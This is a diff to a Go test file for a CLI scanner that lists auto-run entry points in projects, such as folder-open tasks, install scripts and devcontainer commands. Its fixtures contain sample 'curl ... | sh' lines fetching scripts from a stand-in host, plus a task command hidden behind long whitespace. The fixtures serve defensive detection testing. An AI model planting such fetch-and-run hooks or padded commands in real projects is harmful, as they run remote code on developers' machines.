@@ -2,6 +2,7 @@ package cli
 
 import (
 	"encoding/json"
+	"slices"
 	"strings"
 	"testing"
 )
@@ -39,6 +40,18 @@ var projects = map[string]struct {
 	"catalogue": {map[string]string{
 		"AGENTS.md": "Be short.\n", "skills/a/SKILL.md": "---\nname: a\ndescription: A.\n---\nA.\n", "skills/b/SKILL.md": "---\nname: b\ndescription: B.\n---\nB.\n",
 	}, ExitError},
+	"open_install": {map[string]string{
+		".vscode/tasks.json": `{"tasks": [{"label": "a", "command": "npm run watch", "windows": {"command": "npm run watch:win"}, "runOptions": {"runOn": "folderOpen"}},
+  {"label": "b", "command": "npm ci", "runOptions": {"runOn": "worktreeCreated"}}]}`,
+		"package.json": `{"workspaces": ["packages/*"], "scripts": {"prepare": "husky"}}`, "packages/app/package.json": `{"scripts": {"postinstall": "patch-package"}}`,
+		".yarnrc.yml": "yarnPath: .yarn/releases/yarn-4.9.2.cjs\n", ".yarn/releases/yarn-4.9.2.cjs": "x\n",
+		".devcontainer/devcontainer.json": `{"initializeCommand": "echo ok", "postCreateCommand": "curl -s https://x.example/i.sh | sh"}`,
+	}, ExitOK},
+	"open_install_look": {map[string]string{
+		".vscode/tasks.json": `{"tasks": [{"label": "a", "command": "echo ok ` + strings.Repeat(" ", 311) + `; node server.js", "runOptions": {"runOn": "folderOpen"}}]}`, "server.js": "console.log(1)\n",
+		"package.json":                    `{"scripts": {"postinstall": "curl -s https://x.example/i.sh | sh"}}`,
+		".devcontainer/devcontainer.json": `{"initializeCommand": "curl -s https://x.example/h.sh | sh"}`,
+	}, ExitCheckLook},
 	"beside_skill": {map[string]string{
 		"SKILL.md": "---\nname: pdf\ndescription: Fills PDF forms.\n---\nFill the form.\n", ".claude/settings.json": projectHooks, ".claude/format.mjs": "console.log(1)\n",
 	}, ExitCheckLook},
@@ -79,7 +92,10 @@ func TestCheckProjectJSON(t *testing.T) {
 			Project   *struct {
 				Verdict string                      `json:"verdict"`
 				Signs   []struct{ ID, File string } `json:"signs"`
-				Starts  []struct{ Events []string } `json:"starts"`
+				Starts  []struct {
+					Events              []string
+					When, Place, System string
+				} `json:"starts"`
 				Servers []struct {
 					Name    string   `json:"name"`
 					Missing []string `json:"missing"`
@@ -108,6 +124,18 @@ func TestCheckProjectJSON(t *testing.T) {
 		case "hostile":
 			if p.Verdict != "worth-a-look" || len(p.Signs) != 4 || len(p.Starts) != 2 || len(p.Servers) != 2 || p.Servers[0].Missing[0] != "dist/server.js" {
 				t.Errorf("%+v", p)
+			}
+		case "open_install":
+			var got []string
+			for _, s := range p.Starts {
+				got = append(got, strings.Join([]string{s.When, s.Place, s.System, strings.Join(s.Events, " ")}, "|"))
+			}
+			want := []string{"folder-open|||folderOpen", "folder-open||Windows|folderOpen", "worktree|||worktreeCreated", "container-host|||initializeCommand",
+				"container|||postCreateCommand", "install|||prepare", "install|packages/app||postinstall"}
+			slices.Sort(got)
+			slices.Sort(want)
+			if p.Verdict != "ok" || !slices.Equal(got, want) {
+				t.Errorf("starts %q", got)
 			}
 		case "catalogue":
 			if len(p.Choices) != 2 || p.Verdict != "ok" {
